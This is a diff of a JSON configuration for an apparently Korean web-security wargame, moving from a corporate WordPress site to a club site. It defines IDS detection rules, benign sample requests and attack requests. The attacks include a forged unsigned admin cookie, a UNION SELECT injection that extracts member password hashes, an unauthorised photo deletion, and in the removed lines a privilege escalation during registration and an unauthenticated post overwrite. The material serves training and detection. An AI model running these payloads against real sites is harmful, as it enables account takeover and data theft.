@@ -1,40 +1,41 @@
 {
   "wargame": {
-    "name": "기업 사이트",
-    "lead": "WordPress, MySQL",
-    "about": "WordPress로 운영하는 기업 사이트입니다. 회원가입, 개인정보 동의, 외부 기고 접수 기능을 플러그인으로 붙여 씁니다."
+    "name": "동아리 웹사이트",
+    "lead": "WordPress, PHP, MariaDB",
+    "about": "2024년 7월의 동아리 웹사이트입니다. 회원 로그인, 보안뉴스, 갤러리를 WordPress 플러그인으로 운영합니다."
   },
   "document": {
-    "image": "862b76ba-2116-4699-8f66-c06ab6b638a9",
+    "image": "5d5fe0fd-494e-4f10-a967-73d274b5421a",
     "port": 80,
     "judge_files": [
+      "reset",
       "check"
     ],
-    "ids_rules": "alert http $EXTERNAL_NET any -> $HOME_NET any (msg:\"WordPress privilege escalation - wp_capabilities[administrator] or an accented look-alike key in registration form\"; flow:established,to_server; http.method; content:\"POST\"; http.request_body; pcre:\"/pabilities(%5b|\\[)administrator(%5d|\\])/i\"; classtype:web-application-attack; sid:9000201; rev:2;)\n\nalert http $EXTERNAL_NET any -> $HOME_NET any (msg:\"WordPress option change via admin-ajax - users_can_register\"; flow:established,to_server; http.uri; content:\"admin-ajax.php\"; http.request_body; content:\"users_can_register\"; classtype:web-application-attack; sid:9000202; rev:1;)\n\nalert http $EXTERNAL_NET any -> $HOME_NET any (msg:\"WordPress post overwrite - rbsm_submit_post with an existing postId\"; flow:established,to_server; http.uri; content:\"admin-ajax.php\"; http.request_body; content:\"action=rbsm_submit_post\"; pcre:\"/(^|&)postId=0*[1-9]/\"; classtype:web-application-attack; sid:9000203; rev:1;)\n",
+    "ids_rules": "alert http $EXTERNAL_NET any -> $HOME_NET any (msg:\"MangBoard login cookie with no signature - CVE-2026-75977\"; flow:established,to_server; http.cookie; content:\"mb_\"; pcre:\"/mb_[0-9a-f]{32}=[^|%]+(%7C|\\|)[0-9]*(%7C|\\|)(%7C|\\|)/i\"; classtype:web-application-attack; sid:9000211; rev:1;)\n\nalert http $EXTERNAL_NET any -> $HOME_NET any (msg:\"MangBoard member record change - board_name=users\"; flow:established,to_server; http.method; content:\"POST\"; http.request_body; content:\"board_name\"; content:\"users\"; within:40; classtype:web-application-attack; sid:9000212; rev:1;)\n\nalert http $EXTERNAL_NET any -> $HOME_NET any (msg:\"MangBoard post with a SQL query in it - union select\"; flow:established,to_server; http.method; content:\"POST\"; http.request_body; content:\"mb_board\"; pcre:\"/union[^&]{1,20}select/i\"; classtype:web-application-attack; sid:9000213; rev:1;)\n\nalert http $HOME_NET any -> $EXTERNAL_NET any (msg:\"WordPress password hash in a response - $P$\"; flow:established,to_client; http.response_body; content:\"|24|P|24|B\"; classtype:web-application-attack; sid:9000214; rev:1;)\n\nalert http $EXTERNAL_NET any -> $HOME_NET any (msg:\"KBoard photo delete - kboard_media_delete CVE-2026-88910\"; flow:established,to_server; http.method; content:\"POST\"; http.request_body; content:\"kboard_media_delete\"; classtype:web-application-attack; sid:9000215; rev:1;)\n",
     "objectives": [
       {
-        "key": "corp-rogue-admin",
-        "name": "무단 관리자 계정 생성",
-        "judge": "check",
-        "check": "rogue_admin"
+        "key": "club-member-db",
+        "name": "회원 DB 유출",
+        "judge": "values_any",
+        "min_matched": 1
       },
       {
-        "key": "corp-self-registration",
-        "name": "관리자 권한 회원가입 허용",
+        "key": "club-board-admin",
+        "name": "일반 계정을 게시판 관리자로 변경",
         "judge": "check",
-        "check": "option_flip"
+        "check": "board_admin"
       },
       {
-        "key": "corp-content-overwrite",
-        "name": "글 무단 작성과 변조",
+        "key": "club-news-photo",
+        "name": "보안뉴스 사진 삭제",
         "judge": "check",
-        "check": "content_write"
+        "check": "news_photo"
       }
     ],
     "benign_requests": [
       {
-        "name": "corp-normal-home",
-        "title": "메인 페이지 접속",
+        "name": "club-normal-home",
+        "title": "첫 화면 접속",
         "correlation": "marker",
         "request": {
           "method": "GET",
@@ -42,209 +43,227 @@
         }
       },
       {
-        "name": "corp-normal-registration-page",
-        "title": "회원가입 페이지 조회",
+        "name": "club-normal-news",
+        "title": "보안뉴스 목록 조회",
         "correlation": "marker",
         "request": {
           "method": "GET",
+          "path": "/",
+          "params": {
+            "page_id": "169"
+          }
+        }
+      },
+      {
+        "name": "club-normal-news-view",
+        "title": "보안뉴스 글 읽기",
+        "correlation": "marker",
+        "request": {
+          "method": "GET",
+          "path": "/",
+          "params": {
+            "page_id": "169",
+            "mod": "document",
+            "uid": "1318"
+          }
+        }
+      },
+      {
+        "name": "club-normal-news-search",
+        "title": "보안뉴스 검색",
+        "correlation": "marker",
+        "request": {
+          "method": "GET",
+          "path": "/",
+          "params": {
+            "page_id": "169",
+            "keyword": "SQL Injection으로 DB 유출",
+            "target": ""
+          }
+        }
+      },
+      {
+        "name": "club-normal-sign-in",
+        "title": "회원 로그인",
+        "correlation": "marker",
+        "request": {
+          "method": "POST",
           "path": "/wp-login.php",
-          "params": {
-            "action": "register"
+          "headers": {
+            "Cookie": "wordpress_test_cookie=WP%20Cookie%20check"
+          },
+          "data": {
+            "log": "minseo",
+            "pwd": "minseo1234",
+            "wp-submit": "로그인",
+            "redirect_to": "/?page_id=1003",
+            "testcookie": "1"
           }
-        }
+        },
+        "expected_status": 302
       },
       {
-        "name": "corp-normal-search",
-        "title": "사이트 내 검색",
+        "name": "club-normal-gallery-sorted",
+        "title": "갤러리를 제목 순서로 조회",
         "correlation": "marker",
         "request": {
           "method": "GET",
           "path": "/",
           "params": {
-            "s": "quarterly report"
+            "page_id": "1003",
+            "vid": "3",
+            "order_by": "fn_title",
+            "order_type": "asc"
           }
         }
       },
       {
-        "name": "corp-normal-registration",
-        "title": "일반 회원가입",
-        "correlation": "marker",
-        "timeout": 30,
-        "request": {
-          "method": "POST",
-          "path": "/register/",
-          "prefetch": {
-            "from": "/register/",
-            "pattern": "name=\"_wpnonce\" value=\"([a-f0-9]+)\""
-          },
-          "data": {
-            "form_id": "5",
-            "_wpnonce": "{nonce}",
-            "um_request": "",
-            "_wp_http_referer": "/register/",
-            "user_login-5": "sujin.han",
-            "first_name-5": "Sujin",
-            "last_name-5": "Han",
-            "user_email-5": "sujin.han@naver.com",
-            "user_password-5": "Maple-Leaf-0612",
-            "confirm_user_password-5": "Maple-Leaf-0612"
-          }
-        }
-      },
-      {
-        "name": "corp-normal-search-careers",
-        "title": "채용 검색",
+        "name": "club-normal-gallery-member",
+        "title": "로그인한 회원이 갤러리 조회",
         "correlation": "marker",
         "request": {
           "method": "GET",
           "path": "/",
           "params": {
-            "s": "C#/.NET 개발자 채용"
+            "page_id": "1003"
+          },
+          "headers": {
+            "Cookie": "mb_access_token=q7TzVw3KxB9sLm2RcYhD; mb_838b93ff7b5b2d1e5c466f5ed5fdf5ee=jiwoo%7C1893456000%7C6cf04c80c3b73e141c617b7d72158295%7CMB"
           }
         }
       },
       {
-        "name": "corp-normal-registration-korean-name",
-        "title": "한글 이름으로 회원가입",
+        "name": "club-normal-gallery-comment",
+        "title": "갤러리 글에 댓글 쓰기",
         "correlation": "marker",
-        "timeout": 30,
         "request": {
           "method": "POST",
-          "path": "/register/",
+          "path": "/wp-admin/admin-ajax.php",
           "prefetch": {
-            "from": "/register/",
-            "pattern": "name=\"_wpnonce\" value=\"([a-f0-9]+)\""
+            "from": "/?page_id=1003&vid=5",
+            "pattern": "mb_nonce_value=(?P<value>[0-9a-f]+)&mb_nonce_time=(?P<time>[0-9]+)&wp_nonce_value=(?P<wp>[0-9a-f]+)"
+          },
+          "headers": {
+            "Cookie": "mb_access_token=q7TzVw3KxB9sLm2RcYhD; mb_838b93ff7b5b2d1e5c466f5ed5fdf5ee=jiwoo%7C1893456000%7C6cf04c80c3b73e141c617b7d72158295%7CMB"
           },
           "data": {
-            "form_id": "5",
-            "_wpnonce": "{nonce}",
-            "um_request": "",
-            "_wp_http_referer": "/register/",
-            "user_login-5": "hyunwoo",
-            "first_name-5": "현우",
-            "last_name-5": "정",
-            "user_email-5": "hyunwoo.jung@gmail.com",
-            "user_password-5": "Jhw-0419-blue",
-            "confirm_user_password-5": "Jhw-0419-blue"
-          }
-        }
-      },
-      {
-        "name": "corp-normal-registration-strong-password",
-        "title": "특수문자 비밀번호로 회원가입",
-        "correlation": "marker",
-        "timeout": 30,
-        "request": {
-          "method": "POST",
-          "path": "/register/",
-          "prefetch": {
-            "from": "/register/",
-            "pattern": "name=\"_wpnonce\" value=\"([a-f0-9]+)\""
-          },
-          "data": {
-            "form_id": "5",
-            "_wpnonce": "{nonce}",
-            "um_request": "",
-            "_wp_http_referer": "/register/",
-            "user_login-5": "minji.park",
-            "first_name-5": "Minji",
-            "last_name-5": "Park",
-            "user_email-5": "minji.park@kakao.com",
-            "user_password-5": "Hanriver&Sunset!2026",
-            "confirm_user_password-5": "Hanriver&Sunset!2026"
+            "action": "mb_comment",
+            "board_name": "gallery",
+            "mode": "comment",
+            "board_action": "write",
+            "parent_pid": "5",
+            "user_name": "24_한지우",
+            "content": "2주차 자료에 <script> 태그 예제도 있나요? alert(1)이 안 떠서요.",
+            "mb_nonce_value": "{value}",
+            "mb_nonce_time": "{time}",
+            "wp_nonce_value": "{wp}"
           }
         }
       }
     ],
     "attack_requests": [
       {
-        "name": "corp-rogue-admin",
-        "title": "회원가입 요청에 관리자 권한을 끼워 넣는 권한 상승",
-        "expect": "[administrator]",
+        "name": "club-forged-admin",
+        "title": "서명 없는 관리자 쿠키로 회원 등급 변경",
         "correlation": "marker",
-        "timeout": 30,
         "request": {
           "method": "POST",
-          "path": "/register/",
-          "prefetch": {
-            "from": "/register/",
-            "pattern": "name=\"_wpnonce\" value=\"([a-f0-9]+)\""
+          "path": "/wp-admin/admin-ajax.php",
+          "headers": {
+            "Cookie": "mb_838b93ff7b5b2d1e5c466f5ed5fdf5ee=webadmin%7C0%7C%7CMB"
           },
           "data": {
-            "form_id": "5",
-            "_wpnonce": "{nonce}",
-            "um_request": "",
-            "_wp_http_referer": "/register/",
-            "user_login-5": "northwind_intern",
-            "first_name-5": "North",
-            "last_name-5": "Wind",
-            "user_email-5": "northwind_intern@example.com",
-            "user_password-5": "Str0ng-Pass-9271",
-            "confirm_user_password-5": "Str0ng-Pass-9271",
-            "wp_càpabilities[administrator]": "1"
+            "action": "mb_board",
+            "board_name": "users",
+            "mode": "write",
+            "board_action": "modify",
+            "board_pid": "4",
+            "user_level": "10",
+            "mb_nonce_value": "1",
+            "mb_nonce_time": "1"
           }
         },
+        "expect": "board_name=users",
         "objectives": [
-          "corp-rogue-admin"
+          "club-board-admin"
         ]
       },
       {
-        "name": "corp-option-flip",
-        "title": "플러그인 취약점으로 회원가입 허용 옵션 변경",
-        "expect": "users_can_register",
+        "name": "club-sqli-post",
+        "title": "갤러리 글 제목을 SQL 문으로 수정",
         "correlation": "marker",
         "request": {
           "method": "POST",
           "path": "/wp-admin/admin-ajax.php",
           "prefetch": {
-            "from": "/",
-            "pattern": "\"ajaxSecurity\":\"([a-f0-9]+)\""
+            "from": "/?page_id=1003",
+            "pattern": "mb_nonce_value=(?P<value>[0-9a-f]+)&mb_nonce_time=(?P<time>[0-9]+)&wp_nonce_value=(?P<wp>[0-9a-f]+)"
           },
+          "headers": {
+            "Cookie": "mb_838b93ff7b5b2d1e5c466f5ed5fdf5ee=webadmin%7C0%7C%7CMB"
+          },
+          "data": {
+            "action": "mb_board",
+            "board_name": "gallery",
+            "mode": "write",
+            "board_action": "modify",
+            "board_pid": "2",
+            "title": ")) union select pid,1,1,1,1,1,concat(user_id,0x3a,passwd),1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1,1 from mb_users-- \\",
+            "content": "x",
+            "mb_nonce_value": "{value}",
+            "mb_nonce_time": "{time}",
+            "wp_nonce_value": "{wp}"
+          }
+        },
+        "expect": "union select",
+        "objectives": []
+      },
+      {
+        "name": "club-sqli-read",
+        "title": "그 글을 제목 순서로 열어 회원 DB 조회",
+        "correlation": "marker",
+        "request": {
+          "method": "GET",
+          "path": "/",
           "params": {
-            "action": "wpgdprc_process_action",
-            "security": "{nonce}"
-          },
-          "data": {
-            "data": "{\"type\":\"save_setting\",\"append\":false,\"option\":\"users_can_register\",\"value\":\"1\"}"
+            "page_id": "1003",
+            "vid": "2",
+            "order_by": "fn_title",
+            "order_type": "asc"
           }
         },
+        "expect": "password hash",
         "objectives": [
-          "corp-self-registration"
+          "club-member-db"
         ]
       },
       {
-        "name": "corp-content-write",
-        "title": "인증 없이 남의 게시글 덮어쓰기",
-        "expect": "rbsm_submit_post",
+        "name": "club-photo-delete",
+        "title": "KBoard 미디어 기능의 권한 검증 누락 악용",
         "correlation": "marker",
         "request": {
           "method": "POST",
-          "path": "/wp-admin/admin-ajax.php",
+          "path": "/",
           "prefetch": {
-            "from": "/submit-a-story/",
-            "pattern": "rbGlobalSubmissionSettings = {\"nonce\":\"([a-f0-9]+)\""
+            "from": "/?action=kboard_media",
+            "pattern": "kboard-media-upload-nonce\" value=\"([0-9a-f]+)\""
           },
           "data": {
-            "action": "rbsm_submit_post",
-            "_nonce": "{nonce}",
-            "formId": "1",
-            "postId": "1",
-            "title": "Defaced by an unauthenticated guest",
-            "excerpt": "overwritten without owning this post",
-            "content": "overwritten without owning this post",
-            "userName": "Anonymous",
-            "userEmail": "anon@example.com"
+            "action": "kboard_media_delete",
+            "media_uid": "350",
+            "kboard-media-upload-nonce": "{nonce}"
           }
         },
+        "expect": "kboard_media_delete",
         "objectives": [
-          "corp-content-overwrite"
+          "club-news-photo"
         ]
       }
     ],
     "missions": [
       {
         "key": "visit",
-        "name": "기업 사이트 접속",
+        "name": "동아리 웹사이트 접속",
         "check": "request /"
       },
       {
@@ -256,11 +275,6 @@
         "key": "whatweb",
         "name": "whatweb 실행",
         "check": "command whatweb"
-      },
-      {
-        "key": "register",
-        "name": "회원가입 페이지에 요청 보내기",
-        "check": "request /register/"
       },
       {
         "key": "ajax",
